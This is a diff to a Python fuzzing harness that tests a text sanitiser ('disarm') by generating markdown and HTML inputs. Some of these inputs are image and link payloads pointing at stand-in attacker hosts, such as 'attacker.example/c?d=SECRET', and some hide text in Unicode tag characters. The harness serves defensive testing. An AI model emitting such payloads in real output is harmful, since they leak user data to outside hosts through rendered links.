@@ -20,15 +20,12 @@ import html
 import json
 import random
 import re
-from html.parser import HTMLParser
 from typing import Callable
 
-from airlock.disarm import BIDI, ZERO_WIDTH, disarm_text
+from airlock.disarm import disarm_text
+from eval.fuzz.disarm_oracle import classify, judge, visible_text
 
 U = "https://attacker.example/c?d=SECRET"
-STRUCTURAL = {"p", "em", "strong", "code", "pre", "ul", "ol", "li", "h1", "h2", "h3", "h4", "h5", "h6", "blockquote", "br", "hr",
-              "table", "thead", "tbody", "tr", "th", "td", "del", "s"}
-URL_ATTRS = {"src", "href", "srcset", "data", "action", "poster", "formaction", "xlink:href", "background", "cite", "ping", "longdesc"}
 
 
 def renderers() -> dict[str, Callable[[str], str]]:
@@ -53,72 +50,6 @@ def renderers() -> dict[str, Callable[[str], str]]:
     return out
 
 
-class _Scan(HTMLParser):
-    def __init__(self) -> None:
-        super().__init__(convert_charrefs=True)
-        self.problems: list[str] = []
-        self.text: list[str] = []
-
-    def handle_starttag(self, tag, attrs):
-        if tag not in STRUCTURAL:
-            self.problems.append(f"element <{tag}>")
-        for k, v in attrs:
-            if k in URL_ATTRS and v is not None:
-                self.problems.append(f"fetchable <{tag} {k}>")
-            elif k == "style" and v and re.search(r"url\s*\(", v, re.I):
-                self.problems.append("css url()")
-            elif k.startswith("on"):
-                self.problems.append(f"event handler {k}")
-
-    handle_startendtag = handle_starttag
-
-    def handle_data(self, data):
-        self.text.append(data)
-
-    def handle_comment(self, data):
-        self.problems.append("html comment")
-
-    def handle_decl(self, decl):
-        self.problems.append("declaration")
-
-    def handle_pi(self, data):
-        self.problems.append("processing instruction")
-
-
-def _bad_char(ch: str) -> str | None:
-    o = ord(ch)
-    if 0xE0000 <= o <= 0xE007F:
-        return "unicode tag"
-    if ch in BIDI:
-        return "bidi"
-    if ch in ZERO_WIDTH:
-        return "zero-width"
-    return None
-
-
-def visible_text(rendered_html: str) -> str:
-    sc = _Scan()
-    sc.feed(rendered_html)
-    sc.close()
-    return "".join(sc.text)
-
-
-def judge(rendered_html: str, markers: list[str]) -> list[str]:
-    sc = _Scan()
-    sc.feed(rendered_html)
-    sc.close()
-    text = "".join(sc.text)
-    probs = list(sc.problems)
-    for ch in set(text):
-        k = _bad_char(ch)
-        if k:
-            probs.append(f"{k} U+{ord(ch):04X} in text")
-    for m in markers:
-        if m not in text:
-            probs.append(f"lost visible text {m}")
-    return sorted(set(probs))
-
-
 # ---- generator ---------------------------------------------------------------------------------------
 def _tags(s: str) -> str:
     return "".join(chr(0xE0000 + ord(c)) for c in s)
@@ -131,7 +62,13 @@ def _pieces(rng: random.Random, k: int) -> list[tuple[str, str | None]]:
                     "HTTPS://ATTACKER.EXAMPLE/C", "https://attacker.example/c?a=1&amp;b=2", "https://attacker.example/c_(x)",
                     "https://a.example/<b>", "ftp://attacker.example/f", "mailto:a@attacker.example", "www.attacker.example/x"])
     ent = "".join(f"&#x{ord(c):x};" for c in "https://attacker.example/c")
+    dom = rng.choice(["attacker.com", "attacker.net", "evil.org", "a.b.attacker.io", "attacker.co.uk", "xn--attacker-9ya.com"])
+    path = rng.choice(["", "/", "/c?d=SECRET", "/p/q.html#frag", ":8443/x"])
     return rng.choice([
+        (f"{v} {dom}{path}", v), (f"{v} //{dom}{path}", v), (f"<//{dom}{path}> {v}", v), (f"{v} www.{dom}{path}", v),
+        (f"{v} a@{dom}", v), (f"{v} ftp.{dom}{path}", v), (f"{v} https://{dom}{path}", v), (f"{v} http://{dom}{path}", v),
+        (f"{v} (https://{dom}{path})", v), (f"{v} <https://{dom}{path}>", v), (f"[{v}](//{dom}{path})", v),
+        (f"{v} mailto:a@{dom}", v), (f"{v}\nhttps://{dom}{path}\n", v), (f"{v} https:\\\\{dom}{path}", v),
         (f"![{v}]({u})", v), (f"![{v}][r{k}]\n\n[r{k}]: {u}", v), (f"![{v}][]\n\n[{v}]: {u}", v), (f"![{v}]({u} \"t\")", v),
         (f"![{v}](<{u}>)", v), (f"[{v}]({u})", v), (f"[{v}][r{k}]\n\n[r{k}]: {u}", v), (f"[{v}]\n\n[{v}]: {u}", v),
         (f"[{v}](<{u}>)", v), (f"<{u}>", None), (f"see {u} now {v}", v), (f"{v} {u}", v), (f"{v} {ent}", v),
@@ -201,6 +138,31 @@ def minimise(text: str, markers: list[str], rends, probe: str) -> str:
     return text
 
 
+LOSS_CASES = ["[r]: https://u.example/x trailing words VIS0", "[](data:VIS0)", "[r]: www.attacker.com/x VIS0"]
+
+
+def sweep(rends=None, draws: int = 1500, seed: int = 0) -> list[dict]:
+    """Every distinct single-piece input the generator can emit, judged on its own. Unlike ddmin output (which shrinks to
+    `//r.e`), these are realistic, readable reproducers: one record per (shape, problem kind)."""
+    rends = rends or renderers()
+    seen: dict[str, dict] = {}
+    for i in range(draws):
+        rng = random.Random(f"sweep:{seed}:{i}")
+        text, marker = _pieces(rng, 0)
+        shape = re.sub(r"VIS\d+", "VIS", text)
+        shape = re.sub(r"attacker\.(?:com|net|example|co\.uk)|evil\.org|a\.b\.attacker\.io|xn--attacker-9ya\.com", "DOM", shape)
+        shape = re.sub(r"/c\?d=SECRET|/p/q\.html#frag|:8443/x|(?<=DOM)/", "PATH", shape)
+        if shape in seen:
+            continue
+        res = check(text, [marker] if marker else [], rends)
+        seen[shape] = {"input": text, "markers": [marker] if marker else [], "problems": res}
+    for text in LOSS_CASES:                    # handcrafted over-removal cases (visible words removed with a malformed construct)
+        res = check(text, ["VIS0"], rends)
+        if res:
+            seen["loss:" + text] = {"input": text, "markers": ["VIS0"], "problems": res}
+    return [v for v in seen.values() if v["problems"]]
+
+
 def run(n: int = 3000, seed: int = 1) -> dict:
     rends = renderers()
     table = {r: {"inputs": 0, "survivors": 0, "kinds": {}} for r in rends}
@@ -229,8 +191,11 @@ def run(n: int = 3000, seed: int = 1) -> dict:
         small = minimise(e["example"], e["markers"], rends, probe)
         findings.append({"finding": key, "renderers": sorted(e["renderers"]), "count": e["count"],
                          "reproducer": small, "disarmed": disarm_text("p", small)[0]})
+    sw = sweep(rends)
+    for f in findings:                         # tag the kind so tests can separate survivors from over-removal
+        f["kind"] = classify(f["finding"])
     return {"harness": "eval.fuzz.disarm_fuzz", "seed": seed, "inputs": n, "renderers": list(rends), "table": table,
-            "findings": findings, "headless_browser": False}
+            "findings": findings, "sweep_reproducers": len(sw), "headless_browser": False}
 
 
 def main() -> int:
@@ -238,8 +203,13 @@ def main() -> int:
     ap.add_argument("--n", type=int, default=3000)
     ap.add_argument("--seed", type=int, default=1)
     ap.add_argument("--out")
+    ap.add_argument("--append", action="store_true", help="append sweep reproducers one way into eval/fuzz/found/disarm/")
     a = ap.parse_args()
     r = run(a.n, a.seed)
+    if a.append:
+        from eval.fuzz import ratchet
+        for v in sweep():
+            ratchet.append_disarm(v, disarm_text("p", v["input"])[0])
     if a.out:
         with open(a.out, "w", encoding="utf-8") as f:
             json.dump(r, f, indent=1, ensure_ascii=False)
